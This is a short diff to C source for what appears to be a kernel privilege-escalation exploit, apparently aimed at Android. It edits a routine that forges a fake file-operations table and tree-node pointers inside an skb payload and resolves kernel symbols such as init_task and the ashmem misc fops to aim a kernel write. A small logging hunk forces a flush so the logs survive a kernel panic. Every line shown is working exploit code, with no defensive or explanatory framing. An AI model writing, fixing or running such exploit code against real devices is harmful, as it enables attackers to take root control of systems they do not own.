@@ -547,7 +547,7 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
   fake_fops = payload_base + FOPS_TABLE_OFF;
   if (payload_mode == PAGE_PAYLOAD_FOPS) {
     fake_parent = fake_fops;
-    fake_right = data_addr(ASHMEM_MISC_FOPS);
+    fake_right = text_addr(ASHMEM_MISC_FOPS);
     fake_left = 0;
     binwrite_target = payload_base + SCRATCH_OFF;
   } else {
@@ -558,7 +558,9 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
   }
 
   uintptr_t write_pc = fake_fops;
-  uintptr_t write_right = data_addr(ASHMEM_MISC_FOPS);
+  uintptr_t write_right = payload_mode == PAGE_PAYLOAD_FOPS
+                              ? text_addr(ASHMEM_MISC_FOPS)
+                              : data_addr(ASHMEM_MISC_FOPS);
   uintptr_t write_left = 0;
   uint64_t waiter_task = text_addr(INIT_TASK);
   uint64_t task_group = text_addr(ROOT_TASK_GROUP);
@@ -952,3 +954,4 @@ void exlog_writef(const char *level, const char *fmt, ...) {
   (void)wr;
   fsync(g_exlog_fd);  /* forced flush: survive kernel panic */
 }
+
